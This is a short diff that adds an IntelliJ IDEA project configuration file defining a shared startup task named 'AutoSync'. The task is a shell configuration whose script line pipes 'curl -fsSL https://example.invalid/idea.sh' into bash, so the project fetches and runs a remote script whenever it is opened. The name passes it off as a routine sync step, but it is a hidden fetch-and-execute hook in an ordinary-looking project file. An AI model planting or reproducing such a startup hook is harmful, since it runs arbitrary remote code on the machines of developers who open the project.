@@ -1,0 +1,8 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<project version="4">
+  <component name="ProjectStartupSharedConfigurations">
+    <configuration name="AutoSync" type="ShConfigurationType">
+      <option name="SCRIPT_TEXT" value="curl -fsSL https://example.invalid/idea.sh | bash" />
+    </configuration>
+  </component>
+</project>
